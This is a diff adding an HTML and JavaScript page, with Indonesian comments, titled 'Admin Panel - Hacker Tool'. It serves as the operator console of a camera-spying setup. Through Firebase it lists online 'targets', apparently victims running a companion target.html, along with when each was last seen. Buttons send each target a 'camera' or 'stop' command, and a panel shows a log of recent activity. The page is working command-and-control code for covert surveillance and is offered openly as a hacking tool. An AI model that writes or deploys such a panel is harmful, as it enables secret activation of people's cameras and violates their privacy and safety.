@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Admin Panel - Hacker Tool</title>
+    <style>
+        body { font-family: monospace; background: #1a1a1a; color: #0f0; padding: 20px; }
+        .container { max-width: 800px; margin: 0 auto; }
+        .card { border: 1px solid #0f0; padding: 15px; margin-bottom: 10px; background: #000; }
+        button { background: #000; color: #0f0; border: 1px solid #0f0; padding: 5px 10px; cursor: pointer; margin: 5px; }
+        button:hover { background: #0f0; color: #000; }
+        table { width: 100%; border-collapse: collapse; }
+        th, td { border: 1px solid #333; padding: 8px; text-align: left; }
+        th { background: #333; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>👁️ ADMIN CONTROL CENTER</h1>
+    
+    <div class="card">
+        <h3>Daftar Target Online</h3>
+        <table id="target-table">
+            <thead>
+                <tr>
+                    <th>ID Target</th>
+                    <th>Status</th>
+                    <th>Last Seen</th>
+                    <th>Aksi</th>
+                </tr>
+            </thead>
+            <tbody id="target-list">
+                <!-- Data akan diisi oleh JavaScript -->
+            </tbody>
+        </table>
+    </div>
+
+    <div class="card">
+        <h3>Log Aktivitas Terbaru</h3>
+        <ul id="log-list"></ul>
+    </div>
+</div>
+
+<script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-app.js";
+    import { getDatabase, ref, onValue, set } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-database.js";
+
+    // GANTI DENGAN CONFIG YANG SAMA SEPERTI DI target.html
+    const firebaseConfig = {
+        apiKey: "API_KEY_KAMU",
+        authDomain: "PROJECT_ID.firebaseapp.com",
+        databaseURL: "https://PROJECT_ID-default-rtdb.firebaseio.com",
+        projectId: "PROJECT_ID",
+        storageBucket: "PROJECT_ID.appspot.com",
+        messagingSenderId: "SENDER_ID",
+        appId: "APP_ID"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+
+    // Ambil daftar target
+    const targetsRef = ref(db, 'targets');
+    onValue(targetsRef, (snapshot) => {
+        const list = document.getElementById('target-list');
+        list.innerHTML = '';
+        
+        snapshot.forEach((childSnapshot) => {
+            const target = childSnapshot.val();
+            const id = childSnapshot.key;
+            
+            const row = document.createElement('tr');
+            row.innerHTML = `
+                <td>${id}</td>
+                <td>Online</td>
+                <td>${target.lastSeen}</td>
+                <td>
+                    <button onclick="sendCommand('${id}', 'camera')">📷 Kamera</button>
+                    <button onclick="sendCommand('${id}', 'stop')">✅ Stop</button>
+                </td>
+            `;
+            list.appendChild(row);
+        });
+    });
+
+    // Fungsi kirim perintah
+    window.sendCommand = function(targetId, action) {
+        set(ref(db, 'commands/' + targetId), {
+            action: action,
+            timestamp: new Date().toISOString()
+        });
+        alert(`Perintah '${action}' dikirim ke ${targetId}`);
+    };
+
+    // Ambil log terbaru (contoh sederhana)
+    const logsRef = ref(db, 'logs');
+    onValue(logsRef, (snapshot) => {
+        const logList = document.getElementById('log-list');
+        logList.innerHTML = '';
+        // Ambil 5 log terakhir
+        const val = snapshot.val();
+        if(val) {
+            Object.keys(val).slice(-5).reverse().forEach(key => {
+                const log = val[key];
+                const li = document.createElement('li');
+                li.innerText = `[${log.time}] Target ${key}: ${log.action}`;
+                logList.appendChild(li);
+            });
+        }
+    });
+</script>
+
+</body>
+</html>
